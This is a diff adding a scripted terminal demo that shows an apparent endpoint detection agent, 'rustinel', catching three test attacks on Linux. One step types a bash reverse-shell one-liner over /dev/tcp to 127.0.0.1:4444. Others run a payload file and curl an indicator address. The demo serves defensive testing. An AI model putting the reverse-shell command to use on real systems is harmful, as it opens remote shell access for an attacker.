@@ -1,0 +1,26 @@
+# README and docs home: the three engines firing on Linux.
+pane 112 16 rustinel :: bash
+pane 112 10 another terminal :: bash
+sleep 1
+show
+sleep 0.4
+0 type sudo ./rustinel run
+0 wait Agent ready
+sleep 1.2
+1 type bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1'
+0 wait Detection triggered.*Reverse Shell
+sleep 1.8
+1 type /tmp/payload
+0 wait Detection triggered.*Yara
+sleep 1.8
+1 type curl --max-time 1 http://203.0.113.1/
+0 wait Detection triggered.*Ioc
+1 wait timed out
+sleep 1.2
+1 key l
+1 type sudo jq -c '[."edr.rule.engine", ."event.action", ."rule.name"]' logs/alerts.json.*
+1 wait Ioc
+sleep 2
+hide
+0 key c
+0 wait Shutdown complete
